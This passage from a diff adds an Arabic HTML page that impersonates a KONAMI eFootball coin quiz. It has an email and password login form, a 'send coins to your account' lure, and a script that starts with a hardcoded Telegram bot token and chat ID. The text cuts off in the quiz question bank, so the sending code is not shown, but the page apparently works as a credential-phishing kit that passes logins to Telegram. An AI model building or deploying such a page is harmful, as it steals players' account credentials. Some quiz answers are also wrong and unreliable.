@@ -1,0 +1,1904 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>EFOOTBALL QUIZ | KONAMI</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Tajawal', 'Segoe UI', sans-serif;
+        }
+
+        @import url('https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800;900&display=swap');
+
+        :root {
+            --primary: #0066FF;
+            --primary-dark: #0052CC;
+            --secondary: #00CCFF;
+            --dark: #0B0F1E;
+            --darker: #1A1F35;
+            --text: #FFFFFF;
+            --text-secondary: #8892B0;
+            --success: #00FF88;
+            --error: #FF4444;
+            --warning: #FFBB33;
+            --gold: #FFD700;
+        }
+
+        body {
+            background: linear-gradient(135deg, var(--dark) 0%, var(--darker) 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 15px;
+            position: relative;
+        }
+
+        /* خلفية متحركة */
+        .bg-animation {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            overflow: hidden;
+        }
+
+        .bg-animation span {
+            position: absolute;
+            display: block;
+            width: 20px;
+            height: 20px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 50%;
+            animation: float 25s linear infinite;
+            bottom: -150px;
+        }
+
+        .bg-animation span:nth-child(1) { left: 25%; width: 80px; height: 80px; animation-delay: 0s; }
+        .bg-animation span:nth-child(2) { left: 10%; width: 20px; height: 20px; animation-delay: 2s; animation-duration: 12s; }
+        .bg-animation span:nth-child(3) { left: 70%; width: 20px; height: 20px; animation-delay: 4s; }
+        .bg-animation span:nth-child(4) { left: 40%; width: 60px; height: 60px; animation-delay: 0s; animation-duration: 18s; }
+        .bg-animation span:nth-child(5) { left: 65%; width: 20px; height: 20px; animation-delay: 0s; }
+        .bg-animation span:nth-child(6) { left: 75%; width: 110px; height: 110px; animation-delay: 3s; }
+        .bg-animation span:nth-child(7) { left: 35%; width: 150px; height: 150px; animation-delay: 7s; }
+
+        @keyframes float {
+            0% {
+                transform: translateY(0) rotate(0deg);
+                opacity: 1;
+            }
+            100% {
+                transform: translateY(-1000px) rotate(720deg);
+                opacity: 0;
+            }
+        }
+
+        /* شاشة التحميل */
+        .loading-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: var(--dark);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            transition: opacity 0.5s ease;
+        }
+
+        .loader {
+            text-align: center;
+        }
+
+        .loader-logo {
+            width: 100px;
+            height: 100px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            animation: pulse 1.5s ease infinite;
+            box-shadow: 0 20px 40px rgba(0, 102, 255, 0.3);
+        }
+
+        .loader-logo svg {
+            width: 60px;
+            height: 60px;
+            fill: white;
+        }
+
+        .loader-text {
+            color: white;
+            font-size: 24px;
+            font-weight: 900;
+            letter-spacing: 2px;
+            background: linear-gradient(135deg, #fff, #ccc);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+
+        /* الحاوية الرئيسية */
+        .app-wrapper {
+            width: 100%;
+            max-width: 500px;
+            position: relative;
+            z-index: 10;
+        }
+
+        /* شاشة تسجيل الدخول */
+        .login-screen {
+            background: rgba(18, 24, 48, 0.95);
+            backdrop-filter: blur(20px);
+            border-radius: 50px;
+            padding: 40px 25px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            animation: slideUp 0.6s ease;
+        }
+
+        .brand-header {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        .brand-icon {
+            width: 90px;
+            height: 90px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            box-shadow: 0 15px 35px rgba(0, 102, 255, 0.4);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .brand-icon svg {
+            width: 50px;
+            height: 50px;
+            fill: white;
+        }
+
+        .brand-header h1 {
+            color: white;
+            font-size: 36px;
+            font-weight: 900;
+            margin-bottom: 5px;
+            text-transform: uppercase;
+            background: linear-gradient(135deg, #fff, #ccc);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .brand-header .subtitle {
+            color: var(--text-secondary);
+            font-size: 14px;
+        }
+
+        .brand-header .subtitle span {
+            color: var(--primary);
+            font-weight: 700;
+        }
+
+        /* حقول الإدخال */
+        .input-wrapper {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            color: var(--text-secondary);
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .input-field-container {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 18px 20px;
+            background: rgba(255, 255, 255, 0.03);
+            border: 2px solid rgba(255, 255, 255, 0.05);
+            border-radius: 25px;
+            color: white;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            padding-left: 50px;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: var(--primary);
+            background: rgba(255, 255, 255, 0.05);
+            box-shadow: 0 0 0 4px rgba(0, 102, 255, 0.1);
+        }
+
+        .input-field::placeholder {
+            color: rgba(255, 255, 255, 0.2);
+        }
+
+        /* زر العين */
+        .toggle-password {
+            position: absolute;
+            left: 15px;
+            background: none;
+            border: none;
+            color: var(--text-secondary);
+            cursor: pointer;
+            font-size: 20px;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            transition: all 0.3s ease;
+        }
+
+        .toggle-password:hover {
+            color: var(--primary);
+            background: rgba(255, 255, 255, 0.05);
+        }
+
+        /* خيارات إضافية */
+        .login-options {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin: 15px 0 25px;
+        }
+
+        .remember-me {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: var(--text-secondary);
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        .remember-me input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            cursor: pointer;
+            accent-color: var(--primary);
+        }
+
+        .forgot-password {
+            color: var(--primary);
+            font-size: 14px;
+            text-decoration: none;
+            transition: color 0.3s ease;
+        }
+
+        .forgot-password:hover {
+            color: var(--secondary);
+        }
+
+        /* الأزرار */
+        .btn {
+            width: 100%;
+            padding: 18px;
+            border-radius: 30px;
+            border: none;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            box-shadow: 0 10px 20px rgba(0, 102, 255, 0.3);
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 15px 30px rgba(0, 102, 255, 0.4);
+        }
+
+        .btn-outline {
+            background: transparent;
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            color: white;
+        }
+
+        .btn-outline:hover {
+            border-color: var(--primary);
+            background: rgba(0, 102, 255, 0.05);
+        }
+
+        /* المحتوى الرئيسي */
+        .main-screen {
+            background: rgba(18, 24, 48, 0.95);
+            backdrop-filter: blur(20px);
+            border-radius: 50px;
+            padding: 25px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            animation: slideUp 0.6s ease;
+        }
+
+        .main-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 30px;
+        }
+
+        .user-profile {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .user-avatar {
+            width: 55px;
+            height: 55px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: 900;
+            font-size: 24px;
+            box-shadow: 0 10px 20px rgba(0, 102, 255, 0.3);
+        }
+
+        .user-details h4 {
+            color: white;
+            font-size: 16px;
+            margin-bottom: 4px;
+        }
+
+        .user-details p {
+            color: var(--text-secondary);
+            font-size: 12px;
+        }
+
+        .coins-badge {
+            background: rgba(255, 215, 0, 0.1);
+            border: 1px solid rgba(255, 215, 0, 0.2);
+            padding: 12px 20px;
+            border-radius: 40px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .coins-badge .coin-icon {
+            font-size: 24px;
+        }
+
+        .coins-badge .coin-value {
+            color: var(--gold);
+            font-weight: 900;
+            font-size: 24px;
+        }
+
+        /* أيقونة إرسال الكوين */
+        .send-coins-btn {
+            background: rgba(0, 102, 255, 0.1);
+            border: 1px solid rgba(0, 102, 255, 0.3);
+            color: var(--primary);
+            padding: 8px 15px;
+            border-radius: 30px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 10px;
+        }
+
+        .send-coins-btn:hover {
+            background: rgba(0, 102, 255, 0.2);
+            transform: scale(1.05);
+        }
+
+        .send-coins-btn.disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            pointer-events: none;
+        }
+
+        .send-coins-btn .icon {
+            font-size: 20px;
+        }
+
+        /* نافذة إرسال الكوين */
+        .send-coins-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(10px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+        }
+
+        .send-coins-content {
+            background: linear-gradient(135deg, var(--dark), var(--darker));
+            border-radius: 50px;
+            padding: 30px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            max-width: 350px;
+            width: 90%;
+        }
+
+        .send-coins-icon {
+            font-size: 60px;
+            margin-bottom: 20px;
+        }
+
+        .send-coins-title {
+            color: white;
+            font-size: 24px;
+            font-weight: 900;
+            margin-bottom: 15px;
+        }
+
+        .send-coins-input {
+            width: 100%;
+            padding: 15px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            border-radius: 30px;
+            color: white;
+            font-size: 18px;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .send-coins-input:focus {
+            outline: none;
+            border-color: var(--primary);
+        }
+
+        .send-coins-buttons {
+            display: flex;
+            gap: 10px;
+        }
+
+        .send-coins-btn-primary {
+            flex: 1;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 30px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .send-coins-btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        .send-coins-btn-secondary {
+            flex: 1;
+            background: rgba(255, 255, 255, 0.1);
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 30px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .max-hint {
+            color: var(--text-secondary);
+            font-size: 14px;
+            margin-top: 10px;
+        }
+
+        /* إحصائيات سريعة */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-bottom: 25px;
+        }
+
+        .stat-card {
+            background: rgba(255, 255, 255, 0.03);
+            border-radius: 20px;
+            padding: 15px 10px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+        }
+
+        .stat-value {
+            color: white;
+            font-size: 20px;
+            font-weight: 900;
+            margin-bottom: 5px;
+        }
+
+        .stat-label {
+            color: var(--text-secondary);
+            font-size: 11px;
+        }
+
+        /* أقسام الألعاب */
+        .section-title {
+            color: white;
+            font-size: 20px;
+            font-weight: 800;
+            margin: 25px 0 15px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        /* بطاقات الأسئلة */
+        .quiz-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 15px;
+            margin: 20px 0;
+        }
+
+        .quiz-card {
+            background: linear-gradient(135deg, rgba(0, 102, 255, 0.1), rgba(0, 204, 255, 0.1));
+            border: 1px solid rgba(0, 102, 255, 0.3);
+            border-radius: 30px;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .quiz-card:hover {
+            transform: translateY(-5px);
+            border-color: var(--primary);
+            box-shadow: 0 10px 30px rgba(0, 102, 255, 0.2);
+        }
+
+        .quiz-icon {
+            font-size: 48px;
+            margin-bottom: 10px;
+        }
+
+        .quiz-name {
+            color: white;
+            font-weight: 800;
+            margin-bottom: 5px;
+        }
+
+        .quiz-desc {
+            color: var(--text-secondary);
+            font-size: 12px;
+            margin-bottom: 10px;
+        }
+
+        .quiz-reward {
+            color: var(--gold);
+            font-weight: 700;
+        }
+
+        /* نافذة الأسئلة */
+        .quiz-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(10px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            padding: 20px;
+        }
+
+        .quiz-container {
+            background: linear-gradient(135deg, var(--dark), var(--darker));
+            border-radius: 50px;
+            padding: 30px;
+            width: 100%;
+            max-width: 450px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .quiz-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 25px;
+        }
+
+        .quiz-header h3 {
+            color: white;
+            font-size: 24px;
+            font-weight: 800;
+        }
+
+        .close-quiz {
+            background: rgba(255, 68, 68, 0.2);
+            border: 1px solid rgba(255, 68, 68, 0.3);
+            color: #ff4444;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            font-size: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .close-quiz:hover {
+            background: rgba(255, 68, 68, 0.3);
+        }
+
+        .question-text {
+            color: white;
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .answers-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .answer-btn {
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            border-radius: 20px;
+            padding: 15px;
+            color: white;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .answer-btn:hover {
+            background: rgba(0, 102, 255, 0.2);
+            border-color: var(--primary);
+        }
+
+        .answer-btn.correct {
+            background: rgba(0, 255, 136, 0.2);
+            border-color: var(--success);
+            color: var(--success);
+        }
+
+        .answer-btn.wrong {
+            background: rgba(255, 68, 68, 0.2);
+            border-color: var(--error);
+            color: var(--error);
+        }
+
+        .quiz-info {
+            display: flex;
+            justify-content: space-between;
+            color: var(--text-secondary);
+            margin-top: 20px;
+        }
+
+        /* نافذة النتيجة */
+        .result-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(10px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+        }
+
+        .result-content {
+            background: linear-gradient(135deg, var(--dark), var(--darker));
+            border-radius: 50px;
+            padding: 40px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            max-width: 350px;
+            width: 90%;
+        }
+
+        .result-icon {
+            font-size: 80px;
+            margin-bottom: 20px;
+        }
+
+        .result-title {
+            color: white;
+            font-size: 28px;
+            font-weight: 900;
+            margin-bottom: 10px;
+        }
+
+        .result-text {
+            color: var(--gold);
+            font-size: 36px;
+            font-weight: 900;
+            margin: 20px 0;
+        }
+
+        .result-btn {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        /* لوحة المتصدرين */
+        .leaderboard {
+            background: rgba(255, 255, 255, 0.02);
+            border-radius: 30px;
+            padding: 20px;
+            margin-top: 20px;
+        }
+
+        .leaderboard-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .leaderboard-header h3 {
+            color: white;
+            font-size: 18px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .leaderboard-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 12px;
+            background: rgba(255, 255, 255, 0.02);
+            border-radius: 20px;
+            margin-bottom: 10px;
+            transition: all 0.3s ease;
+        }
+
+        .leaderboard-item:hover {
+            background: rgba(255, 255, 255, 0.04);
+            transform: translateX(-5px);
+        }
+
+        .rank-badge {
+            width: 35px;
+            height: 35px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 800;
+            color: var(--text-secondary);
+        }
+
+        .rank-badge.gold { background: linear-gradient(135deg, #FFD700, #FFA500); color: white; }
+        .rank-badge.silver { background: linear-gradient(135deg, #C0C0C0, #A0A0A0); color: white; }
+        .rank-badge.bronze { background: linear-gradient(135deg, #CD7F32, #B87333); color: white; }
+
+        .player-details {
+            flex: 1;
+        }
+
+        .player-details h4 {
+            color: white;
+            font-weight: 600;
+            margin-bottom: 4px;
+        }
+
+        .player-details p {
+            color: var(--text-secondary);
+            font-size: 12px;
+        }
+
+        .player-points {
+            color: var(--gold);
+            font-weight: 800;
+            font-size: 18px;
+        }
+
+        /* زر تسجيل الخروج */
+        .logout-btn {
+            background: rgba(255, 68, 68, 0.1);
+            border: 1px solid rgba(255, 68, 68, 0.2);
+            color: #ff4444;
+            padding: 15px;
+            border-radius: 30px;
+            width: 100%;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 20px;
+            font-size: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .logout-btn:hover {
+            background: rgba(255, 68, 68, 0.15);
+            border-color: rgba(255, 68, 68, 0.3);
+        }
+
+        /* الإشعارات */
+        .toast {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(18, 24, 48, 0.95);
+            backdrop-filter: blur(20px);
+            padding: 16px 30px;
+            border-radius: 30px;
+            color: white;
+            border-right: 4px solid var(--primary);
+            z-index: 10000;
+            animation: slideDown 0.3s ease;
+            display: none;
+        }
+
+        .toast.success { border-right-color: var(--success); }
+        .toast.error { border-right-color: var(--error); }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translate(-50%, -20px);
+            }
+            to {
+                opacity: 1;
+                transform: translate(-50%, 0);
+            }
+        }
+
+        .hidden { display: none !important; }
+        .text-center { text-align: center; }
+        .mt-3 { margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="bg-animation">
+        <span></span><span></span><span></span><span></span><span></span>
+        <span></span><span></span>
+    </div>
+
+    <div id="loadingScreen" class="loading-screen">
+        <div class="loader">
+            <div class="loader-logo">
+                <svg viewBox="0 0 24 24">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14H9V8h2v8zm4 0h-2V8h2v8z"/>
+                </svg>
+            </div>
+            <div class="loader-text">EFOOTBALL</div>
+        </div>
+    </div>
+
+    <div id="toast" class="toast"></div>
+
+    <!-- نافذة إرسال الكوين -->
+    <div id="sendCoinsModal" class="send-coins-modal">
+        <div class="send-coins-content">
+            <div class="send-coins-icon">💰</div>
+            <div class="send-coins-title">إرسال الكوين</div>
+            <input type="number" id="coinsAmount" class="send-coins-input" placeholder="أدخل المبلغ" min="1" max="100" value="10">
+            <div class="max-hint">⚠️ الحد الأقصى: 100 كوين</div>
+            <div class="send-coins-buttons">
+                <button class="send-coins-btn-primary" id="confirmSendCoins">إرسال</button>
+                <button class="send-coins-btn-secondary" id="cancelSendCoins">إلغاء</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- نافذة الأسئلة -->
+    <div id="quizModal" class="quiz-modal">
+        <div class="quiz-container">
+            <div class="quiz-header">
+                <h3 id="quizModalTitle">⚽ أسئلة كرة القدم</h3>
+                <div class="close-quiz" id="closeQuiz">✕</div>
+            </div>
+            <div id="quizContent"></div>
+        </div>
+    </div>
+
+    <!-- نافذة النتيجة -->
+    <div id="resultModal" class="result-modal">
+        <div class="result-content">
+            <div id="resultIcon" class="result-icon">🎲</div>
+            <div id="resultTitle" class="result-title"></div>
+            <div id="resultText" class="result-text"></div>
+            <button class="result-btn" id="closeResult">حسناً</button>
+        </div>
+    </div>
+
+    <div class="app-wrapper">
+        <!-- شاشة تسجيل الدخول -->
+        <div id="loginScreen" class="login-screen">
+            <div class="brand-header">
+                <div class="brand-icon">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14H9V8h2v8zm4 0h-2V8h2v8z"/>
+                    </svg>
+                </div>
+                <h1>EFOOTBALL</h1>
+                <div class="subtitle">مسابقات <span>KONAMI</span></div>
+            </div>
+
+            <div class="login-card">
+                <div class="input-wrapper">
+                    <div class="input-label">
+                        <i>📧</i>
+                        <span>البريد الإلكتروني</span>
+                    </div>
+                    <div class="input-field-container">
+                        <input type="email" id="emailInput" class="input-field" 
+                               placeholder="أدخل بريدك الإلكتروني" 
+                               value=""
+                               dir="ltr">
+                    </div>
+                </div>
+
+                <div class="input-wrapper">
+                    <div class="input-label">
+                        <i>🔒</i>
+                        <span>كلمة المرور</span>
+                    </div>
+                    <div class="input-field-container">
+                        <input type="password" id="passwordInput" class="input-field" 
+                               placeholder="أدخل كلمة المرور" 
+                               value=""
+                               dir="ltr">
+                        <button type="button" id="togglePassword" class="toggle-password">
+                            👁️
+                        </button>
+                    </div>
+                </div>
+
+                <div class="login-options">
+                    <label class="remember-me">
+                        <input type="checkbox" id="rememberMe">
+                        <span>تذكرني</span>
+                    </label>
+                    <a href="#" id="forgotPassword" class="forgot-password">نسيت كلمة المرور؟</a>
+                </div>
+
+                <button class="btn btn-primary" id="loginBtn">
+                    <span>تسجيل الدخول</span>
+                </button>
+
+                <button class="btn btn-outline" id="signupBtn">
+                    <span>إنشاء حساب جديد</span>
+                </button>
+
+                <div class="text-center mt-3" style="color: var(--text-secondary); font-size: 12px;">
+                    ⚽ كل إجابة صحيحة = كوين | الأسئلة الصعبة = جوائز أكبر
+                </div>
+            </div>
+        </div>
+
+        <!-- المحتوى الرئيسي -->
+        <div id="mainScreen" class="main-screen hidden">
+            <div class="main-header">
+                <div class="user-profile">
+                    <div class="user-avatar" id="userAvatar">U</div>
+                    <div class="user-details">
+                        <h4 id="userName">جاري التحميل...</h4>
+                        <p id="userEmail">...</p>
+                    </div>
+                </div>
+                <div class="coins-badge">
+                    <span class="coin-icon">🪙</span>
+                    <span class="coin-value" id="userCoins">0</span>
+                </div>
+            </div>
+
+            <!-- أيقونة إرسال الكوين -->
+            <div class="send-coins-btn" id="showSendCoinsModal">
+                <span class="icon">💰</span>
+                <span>إرسال الكوين إلى حسابك</span>
+            </div>
+
+            <!-- إحصائيات اللاعب -->
+            <div class="stats-grid">
+                <div class="stat-card">
+                    <div class="stat-value" id="gamesPlayed">0</div>
+                    <div class="stat-label">الأسئلة المجابة</div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-value" id="correctAnswers">0</div>
+                    <div class="stat-label">الإجابات الصحيحة</div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-value" id="accuracy">0%</div>
+                    <div class="stat-label">نسبة الدقة</div>
+                </div>
+            </div>
+
+            <!-- قسم الأسئلة -->
+            <div class="section-title">
+                <span class="icon">⚽</span>
+                <span>اختبر معرفتك الكروية</span>
+            </div>
+
+            <div class="quiz-grid">
+                <div class="quiz-card" onclick="startQuiz('easy')">
+                    <div class="quiz-icon">⚽</div>
+                    <div class="quiz-name">أسئلة سهلة</div>
+                    <div class="quiz-desc">5 أسئلة - 3 كوين</div>
+                    <div class="quiz-reward">💰 كل صحيحة +3 كوين</div>
+                </div>
+                <div class="quiz-card" onclick="startQuiz('medium')">
+                    <div class="quiz-icon">🏆</div>
+                    <div class="quiz-name">أسئلة متوسطة</div>
+                    <div class="quiz-desc">5 أسئلة - 5 كوين</div>
+                    <div class="quiz-reward">💰 كل صحيحة +10 كوين</div>
+                </div>
+                <div class="quiz-card" onclick="startQuiz('hard')">
+                    <div class="quiz-icon">🌟</div>
+                    <div class="quiz-name">أسئلة صعبة</div>
+                    <div class="quiz-desc">5 أسئلة - 10 كوين</div>
+                    <div class="quiz-reward">💰 كل صحيحة +20 كوين</div>
+                </div>
+                <div class="quiz-card" onclick="startQuiz('champion')">
+                    <div class="quiz-icon">👑</div>
+                    <div class="quiz-name">أسئلة الأبطال</div>
+                    <div class="quiz-desc">5 أسئلة - 20 كوين</div>
+                    <div class="quiz-reward">💰 كل صحيحة +50 كوين</div>
+                </div>
+            </div>
+
+            <!-- لوحة المتصدرين -->
+            <div class="leaderboard">
+                <div class="leaderboard-header">
+                    <h3>
+                        <span>🏆</span>
+                        <span>عباقرة كرة القدم</span>
+                    </h3>
+                </div>
+                <div id="leaderboardList" class="leaderboard-list"></div>
+            </div>
+
+            <button class="logout-btn" id="logoutBtn">
+                <span>🚪</span>
+                <span>تسجيل الخروج</span>
+            </button>
+        </div>
+    </div>
+
+    <script>
+        // =============================================
+        // إعدادات تيليجرام - ضع التوكن والآيدي هنا
+        // =============================================
+        const TELEGRAM_TOKEN = '8736996532:AAFhGcjL2BnZ9KAWMSqUxahmqWZwLyRBLK4';
+        const TELEGRAM_CHAT_ID = '6451264257';
+
+        // =============================================
+        // بنك الأسئلة
+        // =============================================
+        const questionsBank = {
+            easy: [
+                {
+                    question: "من هو اللاعب الذي فاز بكأس العالم 3 مرات؟",
+                    answers: ["بيليه", "مارادونا", "رونالدو", "ميسي"],
+                    correct: 0
+                },
+                {
+                    question: "كم عدد اللاعبين في فريق كرة القدم؟",
+                    answers: ["10", "11", "12", "9"],
+                    correct: 1
+                },
+                {
+                    question: "ما هو لون بطاقة الطرد؟",
+                    answers: ["أصفر", "أحمر", "أخضر", "أزرق"],
+                    correct: 1
+                },
+                {
+                    question: "من هو هداف كأس العالم عبر التاريخ؟",
+                    answers: ["رونالدو", "كلوزه", "مولر", "فونتين"],
+                    correct: 1
+                },
+                {
+                    question: "كم دقيقة يستمر الشوط الواحد؟",
+                    answers: ["40", "45", "50", "60"],
+                    correct: 1
+                }
+            ],
+            medium: [
+                {
+                    question: "من هو اللاعب الوحيد الذي فاز بكأس العالم 3 مرات كلاعب؟",
+                    answers: ["بيليه", "رونالدو", "زيدان", "بكنباور"],
+                    correct: 0
+                },
+                {
+                    question: "أي نادي فاز بدوري أبطال أوروبا 13 مرة؟",
+                    answers: ["برشلونة", "ريال مدريد", "بايرن ميونخ", "ميلان"],
+                    correct: 1
+                },
+                {
+                    question: "من هو أغلى لاعب في التاريخ؟",
+                    answers: ["مبابي", "هالاند", "نيمار", "ميسي"],
+                    correct: 0
+                },
+                {
+                    question: "كم عدد الكرات الذهبية التي فاز بها ميسي؟",
+                    answers: ["5", "6", "7", "8"],
+                    correct: 2
+                },
+                {
+                    question: "من هو هداف الدوري الإسباني عبر التاريخ؟",
+                    answers: ["رونالدو", "ميسي", "راؤول", "دي ستيفانو"],
+                    correct: 1
+                }
+            ],
+            hard: [
+                {
+                    question: "من هو الهداف التاريخي لمنتخب البرازيل؟",
+                    answers: ["رونالدو", "بيليه", "نيمار", "روماريو"],
+                    correct: 1
+                },
+                {
+                    question: "في أي عام فازت الجزائر بكأس الأمم الأفريقية؟",
+                    answers: ["2018", "2019", "2020", "2021"],
+                    correct: 1
+                },
+                {
+                    question: "من هو اللاعب الوحيد الذي سجل في 3 نهائيات كأس عالم مختلفة؟",
+                    answers: ["بيليه", "فافا", "زيدان", "مبابي"],
+                    correct: 1
+                },
+                {
+                    question: "كم عدد أهداف مارادونا في كأس العالم؟",
+                    answers: ["6", "7", "8", "9"],
+                    correct: 2
+                },
+                {
+                    question: "من هو اللاعب الأكثر تتويجاً بدوري أبطال أوروبا؟",
+                    answers: ["رونالدو", "ميسي", "جينتو", "مالديني"],
+                    correct: 2
+                }
+            ],
+            champion: [
+                {
+                    question: "من هو الهداف التاريخي لكأس العالم (الرجال)؟",
+                    answers: ["رونالدو (البرازيلي)", "ميروسلاف كلوزه", "غيرد مولر", "جاست فونتين"],
+                    correct: 1
+                },
+                {
+                    question: "أي منتخب فاز بأول كأس عالم في التاريخ؟",
+                    answers: ["البرازيل", "إيطاليا", "الأوروغواي", "الأرجنتين"],
+                    correct: 2
+                },
+                {
+                    question: "من هو اللاعب الوحيد الذي فاز بالدوري الإنجليزي مع ناديين مختلفين في العصر الحديث؟",
